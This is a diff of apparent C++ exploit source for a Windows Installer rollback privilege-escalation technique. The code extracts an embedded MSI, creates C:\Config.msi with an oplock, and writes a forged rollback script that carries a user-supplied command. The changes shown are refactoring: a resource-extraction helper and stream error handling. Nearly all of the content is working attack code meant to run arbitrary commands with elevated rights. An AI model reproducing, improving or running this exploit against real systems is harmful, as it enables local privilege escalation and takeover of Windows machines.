@@ -39,13 +39,9 @@ int wmain(int argc, wchar_t* argv[])
 
 		const auto& command = args[1];
 
-		auto msi_path = std::wstring{fs::temp_directory_path()} + owl::misc::generate_uuid() + L".msi";
-		std::wcout << std::format(L"[*] Extracting installer to {}...", msi_path) << std::endl;
-		auto msi_data = owl::resource::get_resource(IDR_RCDATA1);
-		std::ofstream msi_file{msi_path, std::ios::binary};
-		msi_file.write(reinterpret_cast<const char*>(msi_data.data()), msi_data.size());
-		msi_file.close();
-		std::wcout << L"[+] Installer extracted." << std::endl;
+		std::wcout << L"[*] Extracting installer..." << std::endl;
+		auto msi_path = owl::resource::export_resource_to_temp(IDR_RCDATA1, L".msi").wstring();
+		std::wcout << std::format(L"[*] Installer extracted to {}...", msi_path) << std::endl;
 
 		auto installer_folder_path = LR"(C:\Config.msi)"s;
 		std::wcout << std::format(L"[*] Creating {} and setting oplock...", installer_folder_path) << std::endl;
@@ -118,6 +114,7 @@ int wmain(int argc, wchar_t* argv[])
 		fs::create_directory(installer_folder_path);
 		auto rbs = owl::misc::build_rbs(L"Whatever", command);
 		std::ofstream rbs_file{rbs_path, std::ios::binary};
+		rbs_file.exceptions(std::fstream::failbit | std::fstream::badbit);
 		rbs_file.write(reinterpret_cast<const char*>(rbs.data()), rbs.size());
 		rbs_file.close();
 
